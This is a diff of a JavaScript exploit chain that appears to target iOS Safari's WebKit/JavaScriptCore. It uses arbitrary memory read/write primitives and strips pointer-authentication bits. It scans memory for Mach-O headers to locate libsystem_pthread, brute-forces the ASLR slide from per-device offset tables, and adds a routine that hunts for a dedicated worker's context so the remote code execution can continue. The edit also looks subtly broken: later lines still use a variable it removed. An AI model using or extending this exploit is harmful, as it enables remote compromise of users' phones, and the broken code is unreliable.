@@ -9305,51 +9305,98 @@ const device_chipset = {
           const pthread_create = read64(pthread_create_got).noPAC();
           print(`pthread_create: ${pthread_create.hex()}`);
           print('pthread_create_offset: ' + pthread_create_offset[ios_version].hex());
+
           print('pc: ' + pthread_create.hex() + ' got: ' + pthread_create_got.hex());
 
+
+
           function _linkeditOf(base) {
+
             const ncmds = Number(read32(base + 0x10n));
+
             const sz = Number(read32(base + 0x14n));
+
             if (ncmds <= 0 || ncmds > 64 || sz <= 0 || sz > 0x20000) return 0n;
+
             let p2 = base + 0x20n;
+
             for (let i2 = 0; i2 < ncmds; i2++) {
+
               const cmd = Number(read32(p2));
+
               const size = Number(read32(p2 + 4n));
+
               if (size < 8) return 0n;
+
               if (cmd === 0x19) {
+
                 let nm = '';
+
                 for (let c = 0; c < 16; c++) { const ch = Number(read32(p2 + 8n + BigInt(c))) & 0xff; if (ch) nm += String.fromCharCode(ch); }
+
                 if (nm.indexOf('__LINKEDIT') === 0) return read64(p2 + 0x18n);
+
               }
+
               p2 += BigInt(size);
+
             }
+
             return 0n;
+
           }
+
+
 
           function _tryDevice(linkedit) {
+
             const t = linkedit_to_device[ios_version] || {};
+
             const tk = Object.keys(t);
+
             let cand = null;
+
             if (t[linkedit.toString()]) cand = t[linkedit.toString()];
+
             else {
+
               let best = null;
+
               for (let i2 = 0; i2 < tk.length; i2++) {
+
                 let d = BigInt(tk[i2]) - linkedit; if (d < 0n) d = -d;
+
                 if (d <= 0x2000000n && (!best || d < best.d)) best = { d: d, m: t[tk[i2]] };
+
               }
+
               if (best) { print('  nearest ' + best.d.hex()); cand = best.m; }
+
             }
+
             if (!cand) return null;
+
             const offs = rce_offsets[cand];
+
             if (!offs) return null;
+
             const sl = globalFuncParseFloat - offs.JavaScriptCore__globalFuncParseFloat;
+
             if ((sl & 0x3fffn) !== 0n) { print('  ' + cand + ' slide_align ' + (sl & 0x3fffn).hex() + ' reject'); return null; }
+
             print('  ' + cand + ' slide_align 0x0 accept');
+
             return cand;
+
           }
 
+
+
           device_model = null;
+
           let _best = null;
+
+
 
           print('jsc_off: ' + (globalFuncParseFloat - jsc_base).hex());
           let _brute_slide = null;
@@ -9373,32 +9420,58 @@ const device_chipset = {
           }
 
 if (!device_model) {
+
             print('pc[0] reading ' + pthread_create.hex());
             print('pc[0]: ' + read64(pthread_create).hex());
+
             const pg = pthread_create & ~0x3fffn;
+
             for (let s2 = 0n; s2 < 0x200n; s2++) {
+
               const b = pg - s2 * 0x4000n;
+
               if (s2 % 16n === 0n) print('scan ' + s2 + ' ' + b.hex());
+
               const hdr = read64(b);
+
               if (hdr !== 0x100000cfeedfacfn && hdr !== 0xfeedfacfn) continue;
+
               print('  MAGIC ' + b.hex());
+
               const le = _linkeditOf(b);
+
               print('  linkedit ' + le.hex());
+
               if (!le) continue;
+
               const dm = _tryDevice(le);
+
               if (dm) { device_model = dm; _best = b; break; }
+
             }
+
           }
+
+
 
           if (!device_model) {
+
             print('RESOLVE FAIL pc=' + pthread_create.hex() + ' ios=' + ios_version.join('.'));
+
             throw new Error('device unresolved - open with ?dm=iPhoneXX,Y');
+
           }
 
+
+
           const libsystem_pthread_base = _best;
+
           chipset = device_chipset[device_model];
+
           offsets = rce_offsets[device_model];
+
           if (!offsets) { print('RESOLVE FAIL no offsets'); throw new Error('device unresolved'); }
+
           print("resolved offsets for " + device_model + ' base=' + libsystem_pthread_base.hex());
           slide = _brute_slide !== null ? _brute_slide : (globalFuncParseFloat - offsets.JavaScriptCore__globalFuncParseFloat);
           print(`slide: ${slide.hex()}`);
@@ -9546,16 +9619,27 @@ if (!device_model) {
     return p_rce;
 }
 async function main() {
+
     for (let att = 1; att <= 6; att++) {
+
         print('attempt ' + att + '/6');
+
         let r = null;
+
         try { r = await _aarw_main(); } catch (e) { print('attempt ' + att + ' threw: ' + e); }
+
         if (r && r.addrof) return r;
+
         print('attempt ' + att + ' failed');
+
         if (att === 3) print('still failing, continuing');
+
     }
+
     print('all attempts failed');
+
     self.postMessage({ type: 'rce_failed' });
+
 }  const rce_begin = Date.now();
   class Encoder {
     constructor(messageName, destinationID) {
@@ -9729,19 +9813,47 @@ async function main() {
           const {
             offsets
           } = p;
-          const contexts = p.read64(offsets.WebCore__ZZN7WebCoreL29allScriptExecutionContextsMapEvE8contexts);
-          print(`contexts: ${contexts.hex()}`);
-          const contexts_length = p.read64(contexts - 8n) >> 32n;           try { print("V24 jit_once=" + read64(offsets.JavaScriptCore__jitAllowList_once).toString(16) + " jit8=" + read64(offsets.JavaScriptCore__jitAllowList + 8n).toString(16)); } catch (e) { print("V24 jit_rb_fail " + String(e)); }           try { print("V24 ctx=" + contexts.toString(16) + " lenw=" + read64(contexts - 8n).toString(16) + " v0=" + read64(contexts + 0x20n).toString(16)); } catch (e) { print("V24 ctx_fail " + String(e)); }
-          print(`contexts_length: ${contexts_length.hex()}`);
-          const dlopen_workers = [];
-          p.dlopen_workers = dlopen_workers;
-          for (let i = 0n; i < contexts_length; ++i) {
-            const ptr = contexts + i * 0x30n;
-            const key = p.read64(ptr);
-            if (!key) continue;
-            const context = p.read64(ptr + 0x20n);
-            const vtable = p.read64(context).noPAC();
-            if (vtable != offsets.WebCore__DedicatedWorkerGlobalScope_vtable) continue;
+          /* ===== V41 robust script-execution-context finder ===== */
+          contexts = 0n;
+          contexts_length = 0n;
+          try { contexts = read64(offsets.WebCore__ZZN7WebCoreL29allScriptExecutionContextsMapEvE8contexts); } catch (e) {}
+          try { contexts_length = read32(contexts - 4n); } catch (e) {}
+          print('contexts_lenght:' + contexts_length.hex());
+          const _vt41 = offsets.WebCore__DedicatedWorkerGlobalScope_vtable.noPAC();
+          const _ok41 = function (v) { return v > 0x1000000000n && v < 0x800000000000n && (v & 7n) === 0n; };
+          const _vw41 = function (q) { try { return read64(q).noPAC(); } catch (e) { return 0n; } };
+          worker = null;
+          let _hit41 = '';
+          const _sym41 = offsets.WebCore__ZZN7WebCoreL29allScriptExecutionContextsMapEvE8contexts;
+          for (const _d41 of [0n, 8n, -8n, 0x10n, -0x10n, 0x20n, -0x20n, 0x4000n, -0x4000n]) {
+            if (worker) break;
+            let _t41 = 0n;
+            try { _t41 = read64(_sym41 + _d41); } catch (e) { continue; }
+            if (!_ok41(_t41)) continue;
+            let _l41 = 0;
+            try { _l41 = Number(read32(_t41 - 4n)); } catch (e) { continue; }
+            print('V41 d=' + _d41.toString() + ' tab=' + _t41.hex() + ' len=' + _l41);
+            if (_l41 <= 0 || _l41 > 64) continue;
+            for (let _i41 = 0; _i41 < _l41; ++_i41) {
+              let _c41 = 0n;
+              try { _c41 = read64(_t41 + 0x30n * BigInt(_i41) + 0x20n); } catch (e) { continue; }
+              if (!_ok41(_c41)) continue;
+              if (_vw41(_c41) === _vt41) { worker = _c41; _hit41 = 'sym' + _d41.toString() + '/' + _i41; break; }
+            }
+          }
+          if (!worker && _ok41(contexts)) {
+            print('V41 scan around ' + contexts.hex());
+            for (let _o41 = -0x20000n; _o41 <= 0x20000n && !worker; _o41 += 8n) {
+              let _c41 = 0n;
+              try { _c41 = read64(contexts + _o41); } catch (e) { continue; }
+              if (!_ok41(_c41)) continue;
+              if (_vw41(_c41) === _vt41) { worker = _c41; _hit41 = 'scan' + _o41.toString(); }
+            }
+          }
+          if (worker) print('V41 worker=' + worker.hex() + ' via ' + _hit41);
+          if (!worker) throw new Error('no worker via map');
+          print('worker: ' + worker.hex());
+          /* ===== end V41 ===== */
             const script = p.read64(context + 0x150n);
             const workerOrWorkletThread = p.read64(context + 0x160n);
             const thread = p.read64(workerOrWorkletThread + 0x28n);
